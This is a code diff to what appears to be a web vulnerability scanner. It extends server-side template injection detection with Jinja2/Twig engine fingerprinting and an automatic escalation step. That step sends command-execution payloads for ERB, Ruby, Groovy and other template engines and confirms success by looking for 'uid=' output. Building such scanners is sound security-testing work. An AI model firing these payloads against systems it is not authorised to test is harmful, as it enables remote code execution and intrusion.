@@ -675,6 +675,19 @@ SSTI_RCE = {
     "EJS": [
         "<%= global.process.mainModule.require('child_process').execSync('id') %>",
     ],
+    "ERB": [
+        "<%= system('id') %>",
+        "<%= `id` %>",
+        "<%= IO.popen('id').read %>",
+    ],
+    "Ruby": [
+        "#{`id`}",
+        "#{system('id')}",
+    ],
+    "Groovy": [
+        "${'id'.execute().text}",
+        "${new String('id'.execute().bytes)}",
+    ],
     "Thymeleaf": [
         "__${T(java.lang.Runtime).getRuntime().exec('id')}__::.x",
     ],
@@ -687,6 +700,57 @@ SSTI_RCE = {
 }
 
 SSTI_ERROR_PROBE = "${{<%[%'\"}}%\\."
+
+
+def _ssti_probe(url, session, param, payload, raw_body=False):
+    if raw_body:
+        return session.post(url, data=payload,
+                            headers={"Content-Type": "text/plain"},
+                            verify=False, timeout=8)
+    if param["type"] == "get":
+        return session.get(_with_param(url, param["name"], payload),
+                           verify=False, timeout=8)
+    return session.post(url, data={param["name"]: payload},
+                        verify=False, timeout=8)
+
+
+def _ssti_refine_engine(url, session, param, engine, raw_body=False):
+    """Split the generic Jinja2/Twig hint with the string-multiply probe.
+
+    {{7*'7'}} -> 7777777 on Jinja2 (Python string repeat) and 49 on Twig
+    (numeric coercion). Any other engine hint is returned unchanged.
+    """
+    low = engine.lower()
+    if "jinja" not in low or "twig" not in low:
+        return engine
+    try:
+        text = _ssti_probe(url, session, param, "{{7*'7'}}", raw_body).text or ""
+    except Exception:  # noqa: BLE001
+        return engine
+    if "7777777" in text:
+        return "Jinja2"
+    if re.search(r"(?<![\d.])49(?![\d.])", text):
+        return "Twig"
+    return engine
+
+
+def _ssti_try_rce(url, session, param, engine, raw_body=False):
+    """Escalate a confirmed template injection to command execution."""
+    for eng, payloads in SSTI_RCE.items():
+        if eng.lower() not in engine.lower():
+            continue
+        for rce in payloads:
+            try:
+                rr = _ssti_probe(url, session, param, rce, raw_body)
+                m = re.search(r"uid=\d+[^\n<]{0,100}", rr.text or "")
+                if m:
+                    finding("CRITICAL",
+                            f"SSTI RCE ({eng}): command execution confirmed",
+                            url, rce, m.group(0))
+                    return True
+            except Exception:  # noqa: BLE001
+                pass
+    return False
 
 
 def test_ssti(url: str, session: requests.Session, params: List[Dict]):
@@ -718,25 +782,11 @@ def test_ssti(url: str, session: requests.Session, params: List[Dict]):
                 if expected in baseline_text or (r.text or "") == baseline_text:
                     continue
                 if expected in r.text:
+                    engine = _ssti_refine_engine(url, session, param, engine)
                     finding("CRITICAL", f"SSTI ({engine}): {param['name']}",
                             url if param["type"] != "get" else test_url,
                             payload, f"Response contained '{expected}' — template evaluated")
-
-                    # Try RCE payloads for detected engine
-                    for eng, rce_payloads in SSTI_RCE.items():
-                        if eng.lower() in engine.lower():
-                            for rce in rce_payloads:
-                                try:
-                                    if param["type"] == "get":
-                                        rce_url = _with_param(url, param["name"], rce)
-                                        rr = session.get(rce_url, verify=False, timeout=8)
-                                    else:
-                                        rr = session.post(url, data={param["name"]: rce}, verify=False, timeout=8)
-                                    if re.search(r'uid=\d+', rr.text):
-                                        finding("CRITICAL", f"SSTI RCE ({eng}): command execution confirmed",
-                                                url, rce, rr.text[:300])
-                                except Exception:
-                                    pass
+                    _ssti_try_rce(url, session, param, engine)
                     break
             except Exception:
                 pass
@@ -783,9 +833,12 @@ def test_ssti_body(url: str, session: requests.Session):
         body = r.text or ""
         if expected in body and expected not in baseline_text \
                 and expected not in payload:
+            engine = _ssti_refine_engine(url, session, None, engine,
+                                         raw_body=True)
             finding("CRITICAL", f"SSTI (body, {engine})", url, payload,
                     f"Response contained '{expected}' — template evaluated: "
                     f"{body[:250]}")
+            _ssti_try_rce(url, session, None, engine, raw_body=True)
             return
 
 
